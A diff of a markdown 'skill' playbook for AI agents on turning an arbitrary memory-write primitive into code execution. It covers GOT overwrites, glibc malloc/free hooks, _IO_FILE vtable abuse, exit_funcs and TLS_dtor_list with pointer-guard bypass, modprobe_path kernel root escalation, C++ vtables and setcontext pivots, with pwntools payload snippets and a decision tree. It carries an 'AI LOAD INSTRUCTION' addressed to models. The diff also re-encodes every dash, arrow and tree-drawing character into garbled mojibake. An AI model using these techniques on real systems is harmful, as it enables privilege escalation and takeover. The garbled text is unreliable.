@@ -1,34 +1,35 @@
----
+﻿---
 name: arbitrary-write-to-rce
+cwe: [CWE-94]
 description: >-
   Arbitrary write to RCE playbook. Use when you have an arbitrary write primitive (from heap exploitation, format string, or OOB write) and need to convert it into code execution by targeting GOT, hooks, _IO_FILE vtable, exit_funcs, TLS_dtor_list, modprobe_path, .fini_array, or C++ vtables.
 ---
 
-# SKILL: Arbitrary Write to Code Execution — Expert Attack Playbook
+# SKILL: Arbitrary Write to Code Execution â€” Expert Attack Playbook
 
 > **AI LOAD INSTRUCTION**: Expert techniques for converting an arbitrary write primitive into code execution. Covers every major overwrite target organized by glibc version compatibility: GOT, __malloc_hook, __free_hook, _IO_FILE vtable, __exit_funcs, TLS_dtor_list, _dl_fini, modprobe_path, .fini_array, C++ vtable, and setcontext gadget. This is the "last mile" skill. Base models often target hooks that no longer exist (post-glibc 2.34) or miss pointer mangling requirements.
 
 ## 0. RELATED ROUTING
 
-- [heap-exploitation](../heap-exploitation/SKILL.md) — obtaining the arbitrary write via heap attacks
-- [format-string-exploitation](../format-string-exploitation/SKILL.md) — obtaining the arbitrary write via %n
-- [stack-overflow-and-rop](../stack-overflow-and-rop/SKILL.md) — stack-based write primitives
-- [binary-protection-bypass](../binary-protection-bypass/SKILL.md) — which targets are available given protection configuration
-- [heap-exploitation IO_FILE_EXPLOITATION.md](../heap-exploitation/IO_FILE_EXPLOITATION.md) — deep _IO_FILE structure exploitation
+- [heap-exploitation](../heap-exploitation/SKILL.md) â€” obtaining the arbitrary write via heap attacks
+- [format-string-exploitation](../format-string-exploitation/SKILL.md) â€” obtaining the arbitrary write via %n
+- [stack-overflow-and-rop](../stack-overflow-and-rop/SKILL.md) â€” stack-based write primitives
+- [binary-protection-bypass](../binary-protection-bypass/SKILL.md) â€” which targets are available given protection configuration
+- [heap-exploitation IO_FILE_EXPLOITATION.md](../heap-exploitation/IO_FILE_EXPLOITATION.md) â€” deep _IO_FILE structure exploitation
 
 ---
 
 ## 1. TARGET SELECTION BY GLIBC VERSION
 
-| Target | glibc < 2.24 | 2.24–2.33 | ≥ 2.34 | Required Knowledge |
+| Target | glibc < 2.24 | 2.24â€“2.33 | â‰¥ 2.34 | Required Knowledge |
 |---|---|---|---|---|
 | GOT overwrite | OK (Partial RELRO) | OK (Partial RELRO) | OK (Partial RELRO) | Binary base |
 | `__malloc_hook` | OK | OK | **Removed** | libc base |
 | `__free_hook` | OK | OK | **Removed** | libc base |
 | `__realloc_hook` | OK | OK | **Removed** | libc base |
 | `_IO_FILE` vtable (direct) | OK | Vtable range check | Vtable range check | libc base + heap |
-| `_IO_FILE` via `_IO_str_jumps` | N/A | OK (2.24–2.27) | Patched | libc base + heap |
-| `_IO_FILE` via `_IO_wfile_jumps` | N/A | OK (≥ 2.28) | OK | libc base + heap |
+| `_IO_FILE` via `_IO_str_jumps` | N/A | OK (2.24â€“2.27) | Patched | libc base + heap |
+| `_IO_FILE` via `_IO_wfile_jumps` | N/A | OK (â‰¥ 2.28) | OK | libc base + heap |
 | `__exit_funcs` | OK | OK | OK | libc base + pointer guard |
 | `TLS_dtor_list` | N/A | N/A | OK | TLS addr + pointer guard |
 | `_dl_fini` / link_map | OK | OK | OK | ld.so base |
@@ -45,7 +46,7 @@ description: >-
 **Replace a function pointer in the Global Offset Table.**
 
 ### Requirements
-- Partial RELRO (`.got.plt` writable) — Full RELRO blocks this entirely
+- Partial RELRO (`.got.plt` writable) â€” Full RELRO blocks this entirely
 
 ### Common Targets
 
@@ -65,7 +66,7 @@ from pwn import fmtstr_payload
 payload = fmtstr_payload(offset, {elf.got['printf']: libc.sym['system']})
 
 # Heap-based GOT overwrite (tcache poisoning)
-# Allocate chunk at GOT address → write system address
+# Allocate chunk at GOT address â†’ write system address
 ```
 
 ---
@@ -114,15 +115,15 @@ See [IO_FILE_EXPLOITATION.md](../heap-exploitation/IO_FILE_EXPLOITATION.md) for 
 | glibc | Method | Vtable Target |
 |---|---|---|
 | < 2.24 | Direct vtable overwrite | Point vtable to fake table with `system` at `__overflow` offset |
-| 2.24–2.27 | `_IO_str_jumps` | Within valid range; `_IO_str_finish` calls `_s._free_buffer` |
-| ≥ 2.28 | `_IO_wfile_jumps` | Wide-char path: `_wide_data->_wide_vtable` not range-checked |
-| ≥ 2.35 | House of Cat | `_IO_wfile_seekoff` → `_IO_switch_to_wget_mode` → fake wide vtable call |
+| 2.24â€“2.27 | `_IO_str_jumps` | Within valid range; `_IO_str_finish` calls `_s._free_buffer` |
+| â‰¥ 2.28 | `_IO_wfile_jumps` | Wide-char path: `_wide_data->_wide_vtable` not range-checked |
+| â‰¥ 2.35 | House of Cat | `_IO_wfile_seekoff` â†’ `_IO_switch_to_wget_mode` â†’ fake wide vtable call |
 
 ### FSOP Trigger
 
 ```python
-# Overwrite _IO_list_all → fake FILE with crafted vtable
-# Trigger via exit() or malloc abort → _IO_flush_all_lockp → _IO_OVERFLOW
+# Overwrite _IO_list_all â†’ fake FILE with crafted vtable
+# Trigger via exit() or malloc abort â†’ _IO_flush_all_lockp â†’ _IO_OVERFLOW
 ```
 
 ---
@@ -159,9 +160,9 @@ If you can overwrite both the function pointer AND the pointer guard (in TLS at 
 
 ---
 
-## 6. TLS_dtor_list (glibc ≥ 2.34)
+## 6. TLS_dtor_list (glibc â‰¥ 2.34)
 
-**Thread-local destructor list — the primary post-2.34 target.**
+**Thread-local destructor list â€” the primary post-2.34 target.**
 
 ```c
 // Called during __call_tls_dtors() in exit flow
@@ -174,7 +175,7 @@ If you can overwrite both the function pointer AND the pointer guard (in TLS at 
 ```
 TLS area (pointed by fs register on x86-64)
 tls_dtor_list is a thread-local variable in libc
-Typically at fs:[offset] — offset found via libc symbol or brute-force
+Typically at fs:[offset] â€” offset found via libc symbol or brute-force
 ```
 
 ### Exploitation
@@ -187,7 +188,7 @@ entry = p64(mangled_func_ptr)  # func (mangled with pointer guard)
 entry += p64(arg_value)         # obj (passed as argument to func)
 entry += p64(0)                 # next = NULL (end of list)
 # 4. Write entry to heap, set tls_dtor_list to point to it
-# 5. Trigger: exit() → __call_tls_dtors() → func(obj)
+# 5. Trigger: exit() â†’ __call_tls_dtors() â†’ func(obj)
 ```
 
 ---
@@ -212,7 +213,7 @@ for each loaded library (link_map entry):
 1. Corrupt a `link_map` entry's `l_addr` (relocation base) to shift the FINI_ARRAY pointer
 2. Or corrupt `l_info[DT_FINI_ARRAY]` to point to fake array
 3. Fake array contains target function pointer (system, one_gadget)
-4. Trigger: `exit()` → `_dl_fini` → calls fake destructor
+4. Trigger: `exit()` â†’ `_dl_fini` â†’ calls fake destructor
 
 **Advantage**: No pointer mangling (function pointers in FINI_ARRAY are not mangled).
 
@@ -236,7 +237,7 @@ kernel_write(modprobe_path_addr, b'/tmp/x\x00')
 # echo -ne '\xff\xff\xff\xff' > /tmp/trigger
 # chmod +x /tmp/trigger
 # /tmp/trigger
-# → kernel calls modprobe_path ("/tmp/x") as root
+# â†’ kernel calls modprobe_path ("/tmp/x") as root
 ```
 
 See [kernel-exploitation](../kernel-exploitation/SKILL.md) for kernel write primitives.
@@ -265,11 +266,11 @@ See [kernel-exploitation](../kernel-exploitation/SKILL.md) for kernel write prim
 
 ```cpp
 // C++ objects with virtual functions have a vptr at offset 0
-// vptr → vtable → array of function pointers
+// vptr â†’ vtable â†’ array of function pointers
 // Overwrite vptr to point to fake vtable with controlled function pointers
 
 // Object layout:
-// +0x00: vptr → [vtable_entry_0, vtable_entry_1, ...]
+// +0x00: vptr â†’ [vtable_entry_0, vtable_entry_1, ...]
 // +0x08: member data...
 ```
 
@@ -278,7 +279,7 @@ See [kernel-exploitation](../kernel-exploitation/SKILL.md) for kernel write prim
 # 2. Create fake vtable in controlled memory:
 fake_vtable = p64(0)              # offset -0x10 (RTTI info)
 fake_vtable += p64(0)             # offset -0x08 (RTTI info)
-fake_vtable += p64(target_func)   # virtual function 0 → system / one_gadget
+fake_vtable += p64(target_func)   # virtual function 0 â†’ system / one_gadget
 fake_vtable += p64(target_func)   # virtual function 1
 # 3. Overwrite vptr to point to fake_vtable + 0x10 (skip RTTI prefix)
 # 4. Trigger: call virtual function on the object
@@ -288,17 +289,17 @@ fake_vtable += p64(target_func)   # virtual function 1
 
 ## 11. setcontext GADGET
 
-`setcontext` in libc loads registers from a `ucontext_t` structure — useful as a pivot gadget.
+`setcontext` in libc loads registers from a `ucontext_t` structure â€” useful as a pivot gadget.
 
 ### glibc < 2.29
 
 ```c
 // setcontext+53: loads registers from [rdi + offsets]
 // RDI = first argument = pointer to controlled buffer
-// Sets RSP, RIP, and all other registers → full control
+// Sets RSP, RIP, and all other registers â†’ full control
 ```
 
-### glibc ≥ 2.29
+### glibc â‰¥ 2.29
 
 ```c
 // setcontext+61: loads registers from [rdx + offsets]
@@ -309,11 +310,11 @@ fake_vtable += p64(target_func)   # virtual function 1
 ```python
 # Common pattern with __free_hook (pre-2.34):
 # __free_hook = setcontext + 61
-# free(chunk) → setcontext(chunk) where chunk contains fake ucontext
-# From ucontext: set RSP to ROP chain, RIP to ret → ROP continues
+# free(chunk) â†’ setcontext(chunk) where chunk contains fake ucontext
+# From ucontext: set RSP to ROP chain, RIP to ret â†’ ROP continues
 
 # Post-2.34: combine with _IO_FILE exploitation
-# _IO_FILE vtable call passes fp as first arg → use gadget to move to rdx → setcontext
+# _IO_FILE vtable call passes fp as first arg â†’ use gadget to move to rdx â†’ setcontext
 ```
 
 ---
@@ -323,39 +324,39 @@ fake_vtable += p64(target_func)   # virtual function 1
 ```
 You have an arbitrary write primitive. What to target?
 
-├── What's the RELRO level?
-│   ├── None / Partial → GOT overwrite (simplest, most reliable)
-│   │   └── printf→system, free→system, atoi→system
-│   └── Full RELRO → GOT read-only, choose alternative:
-│
-├── What glibc version?
-│   ├── < 2.34 (hooks available)
-│   │   ├── __free_hook = system → free("/bin/sh") [easiest]
-│   │   ├── __malloc_hook = one_gadget → trigger malloc [if constraints met]
-│   │   └── __realloc_hook + __malloc_hook realloc trick [adjust stack alignment]
-│   │
-│   ├── ≥ 2.34 (no hooks)
-│   │   ├── Know pointer guard (fs:[0x30])?
-│   │   │   ├── YES → __exit_funcs or TLS_dtor_list
-│   │   │   └── NO → overwrite pointer guard to 0 first, then exit_funcs
-│   │   ├── _IO_FILE + _IO_wfile_jumps (House of Apple 2 / Cat)
-│   │   │   └── Need: libc base + heap address + controllable FILE structure
-│   │   ├── _dl_fini link_map corruption
-│   │   │   └── Need: ld.so base address
-│   │   └── .fini_array (if writable)
-│   │       └── Need: binary base (no PIE, or PIE base leaked)
-│   │
-│   └── Any version
-│       ├── Stack return address (if stack address known)
-│       └── C++ vtable (if targeting C++ object with virtual functions)
-│
-├── Kernel write primitive?
-│   ├── modprobe_path (simplest kernel→root)
-│   ├── core_pattern (/proc/sys/kernel/core_pattern)
-│   └── Direct cred structure overwrite
-│
-└── Need to chain read → write → execute?
-    └── setcontext gadget: arbitrary write → pivot RSP → ROP chain
-        ├── glibc < 2.29: setcontext+53 (uses RDI)
-        └── glibc ≥ 2.29: setcontext+61 (uses RDX, need mov rdx, [rdi] gadget)
+â”œâ”€â”€ What's the RELRO level?
+â”‚   â”œâ”€â”€ None / Partial â†’ GOT overwrite (simplest, most reliable)
+â”‚   â”‚   â””â”€â”€ printfâ†’system, freeâ†’system, atoiâ†’system
+â”‚   â””â”€â”€ Full RELRO â†’ GOT read-only, choose alternative:
+â”‚
+â”œâ”€â”€ What glibc version?
+â”‚   â”œâ”€â”€ < 2.34 (hooks available)
+â”‚   â”‚   â”œâ”€â”€ __free_hook = system â†’ free("/bin/sh") [easiest]
+â”‚   â”‚   â”œâ”€â”€ __malloc_hook = one_gadget â†’ trigger malloc [if constraints met]
+â”‚   â”‚   â””â”€â”€ __realloc_hook + __malloc_hook realloc trick [adjust stack alignment]
+â”‚   â”‚
+â”‚   â”œâ”€â”€ â‰¥ 2.34 (no hooks)
+â”‚   â”‚   â”œâ”€â”€ Know pointer guard (fs:[0x30])?
+â”‚   â”‚   â”‚   â”œâ”€â”€ YES â†’ __exit_funcs or TLS_dtor_list
+â”‚   â”‚   â”‚   â””â”€â”€ NO â†’ overwrite pointer guard to 0 first, then exit_funcs
+â”‚   â”‚   â”œâ”€â”€ _IO_FILE + _IO_wfile_jumps (House of Apple 2 / Cat)
+â”‚   â”‚   â”‚   â””â”€â”€ Need: libc base + heap address + controllable FILE structure
+â”‚   â”‚   â”œâ”€â”€ _dl_fini link_map corruption
+â”‚   â”‚   â”‚   â””â”€â”€ Need: ld.so base address
+â”‚   â”‚   â””â”€â”€ .fini_array (if writable)
+â”‚   â”‚       â””â”€â”€ Need: binary base (no PIE, or PIE base leaked)
+â”‚   â”‚
+â”‚   â””â”€â”€ Any version
+â”‚       â”œâ”€â”€ Stack return address (if stack address known)
+â”‚       â””â”€â”€ C++ vtable (if targeting C++ object with virtual functions)
+â”‚
+â”œâ”€â”€ Kernel write primitive?
+â”‚   â”œâ”€â”€ modprobe_path (simplest kernelâ†’root)
+â”‚   â”œâ”€â”€ core_pattern (/proc/sys/kernel/core_pattern)
+â”‚   â””â”€â”€ Direct cred structure overwrite
+â”‚
+â””â”€â”€ Need to chain read â†’ write â†’ execute?
+    â””â”€â”€ setcontext gadget: arbitrary write â†’ pivot RSP â†’ ROP chain
+        â”œâ”€â”€ glibc < 2.29: setcontext+53 (uses RDI)
+        â””â”€â”€ glibc â‰¥ 2.29: setcontext+61 (uses RDX, need mov rdx, [rdi] gadget)
 ```
